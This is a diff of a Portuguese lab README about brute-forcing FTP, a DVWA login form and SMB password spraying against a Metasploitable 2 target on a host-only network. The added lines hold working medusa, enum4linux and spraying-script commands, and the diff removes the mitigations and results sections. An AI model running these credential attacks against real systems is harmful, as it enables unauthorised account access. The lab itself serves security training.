@@ -7,84 +7,29 @@ Simulação de ataques de força bruta em FTP, formulário web (DVWA) e SMB (pas
 - Kali Linux (atacante) e Metasploitable 2 (alvo) em VirtualBox, rede interna (host-only).
 - DVWA rodando dentro do Metasploitable 2.
 
-**IP do Metasploitable 2:** `___________`
-**IP do Kali Linux:** `___________`
-
-> 📸 `/images/topologia.png`
-
 ## Cenário 1 — Força bruta em FTP
 
 ```bash
-medusa -h <IP_metasploitable> -U wordlists/users.txt -P wordlists/passwords.txt -M ftp
+medusa -h 192.168.56.103 -U wordlists/users.txt -P wordlists/passwords.txt -M ftp
 ```
-
-**Resultado:**
-```
-[colar output aqui]
-```
-> 📸 `/images/ftp-resultado.png`
-
 ## Cenário 2 — Formulário web (DVWA)
 
-Nível de segurança do DVWA: **Low**.
-
 ```bash
-medusa -h <IP_dvwa> -U wordlists/users.txt -P wordlists/passwords.txt -M http \
+medusa -h 192.168.56.103 -U wordlists/users.txt -P wordlists/passwords.txt -M http \
   -m DIR:/dvwa/vulnerabilities/brute/ \
   -m FORM:"username=^USER^&password=^PASS^&Login=Login" \
   -m DENY_SIGNAL:"Username and/or password incorrect" \
   -T 4
 ```
-
-Alternativa (Hydra):
-```bash
-hydra -L wordlists/users.txt -P wordlists/passwords.txt <IP_dvwa> http-get-form \
-  "/dvwa/vulnerabilities/brute/:username=^USER^&password=^PASS^&Login=Login:Username and/or password incorrect:H=Cookie: PHPSESSID=<valor>; security=low"
-```
-
-**Resultado:**
-```
-[colar output aqui]
-```
-> 📸 `/images/dvwa-resultado.png`
-
 ## Cenário 3 — Password spraying em SMB
 
 Enumeração de usuários:
 ```bash
-enum4linux -a <IP_metasploitable>
+enum4linux -a 192.168.56.103
 ```
 
 Spraying:
 ```bash
 chmod +x scripts/smb_spray.sh
-./scripts/smb_spray.sh <IP_metasploitable> wordlists/users_enumerados.txt
+./scripts/smb_spray.sh 192.168.56.103 wordlists/users_enumerados.txt
 ```
-
-**Resultado:**
-```
-[colar output aqui]
-```
-> 📸 `/images/smb-resultado.png`
-
-## Resumo dos resultados
-
-| Serviço | Método | Credencial comprometida | Tempo aproximado |
-|---|---|---|---|
-| FTP | Força bruta | | |
-| DVWA | Automação de formulário | | |
-| SMB | Password spraying | | |
-
-## Mitigações
-
-- Bloqueio de conta após N tentativas (lockout policy)
-- Rate limiting / Fail2ban
-- MFA onde possível
-- Desabilitar SMBv1 e sessões nulas
-- Políticas de senha forte + CAPTCHA em formulários
-- Monitoramento de logs / SIEM
-- Segmentação de rede para serviços administrativos
-
-## Conclusões
-
-> [reflexões pessoais sobre o laboratório]
